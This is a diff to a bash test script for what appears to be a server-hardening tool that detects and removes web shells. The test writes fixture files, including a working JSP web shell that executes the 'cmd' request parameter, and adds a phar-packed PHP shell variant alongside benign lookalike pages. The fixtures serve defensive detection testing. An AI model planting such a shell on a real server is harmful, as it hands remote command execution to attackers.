@@ -926,11 +926,13 @@ webshells)   # pages that run commands of visitors, and real programs that only 
   echo '<%@ page import="java.io.*" %><% String c = request.getParameter("cmd"); Process p = Runtime.getRuntime().exec(c); %>' > /var/lib/tomcat10/webapps/x/up.jsp
   # normal pages
   { echo '<?php'; for i in $(seq 90); do echo "// a program that draws graphs with other programs, line $i of its long text"; done; echo '$fp = popen($path . " - ", "w"); $p = proc_open($path, $d, $pipes); fpassthru($fp); $id = $_GET["graph"];'; } > $W/lib/graph.php
+  # a packed program: PHP stops at __HALT_COMPILER, the rest is its content. A page that only mentions the word is read to its end
+  { printf '<?php\nPhar::mapPhar("tool.phar");\n__HALT_COMPILER(); ?>\n'; cat $W/a/tool.php; printf '\0\1\2 GBMB'; } > $W/lib/tool.phar; { echo '<?php'; echo '// __HALT_COMPILER();'; tail -n +2 $W/a/tool.php; } > $W/a/pack.phar
   echo '<?php assert(isset($_REQUEST["id"])); echo htmlspecialchars($_GET["q"]); $db->exec("DELETE FROM t WHERE id=" . (int) $_POST["id"]);' > $W/lib/form.php; echo '<?php echo exec("uptime"); ?>' > $W/lib/uptime.php
   echo '<% out.print(Runtime.getRuntime().totalMemory()); out.print(request.getParameter("x")); %>' > /var/lib/tomcat10/webapps/x/mem.jsp; cp -r $W/lib /srv/orig/
   run 'webshell' --apply --only backdoors
-  for f in $W/a/tool.php $W/small.php $W/var.php $W/as.phtml /var/lib/tomcat10/webapps/x/up.jsp; do check "web shell ${f##*/} is gone" no test -e "$f"; done
-  check "normal pages stay" ls $W/lib/graph.php $W/lib/form.php $W/lib/uptime.php /var/lib/tomcat10/webapps/x/mem.jsp; check "...and are not called web shells" no out 'webshell.*(graph|form|uptime|mem)\.'
+  for f in $W/a/tool.php $W/a/pack.phar $W/small.php $W/var.php $W/as.phtml /var/lib/tomcat10/webapps/x/up.jsp; do check "web shell ${f##*/} is gone" no test -e "$f"; done
+  check "normal pages stay" ls $W/lib/graph.php $W/lib/form.php $W/lib/uptime.php $W/lib/tool.phar /var/lib/tomcat10/webapps/x/mem.jsp; check "...and are not called web shells" no out 'webshell.*(graph|form|uptime|mem|lib/tool)\.'
   bash "$S" --undo "$(last_run)" --no-color </dev/null >/dev/null; check "--undo brings them back" ls $W/a/tool.php $W/small.php /var/lib/tomcat10/webapps/x/up.jsp
   ;;
 traps)   # containers with the rights of root, readable secrets, copies in web folders, programs that pip installed
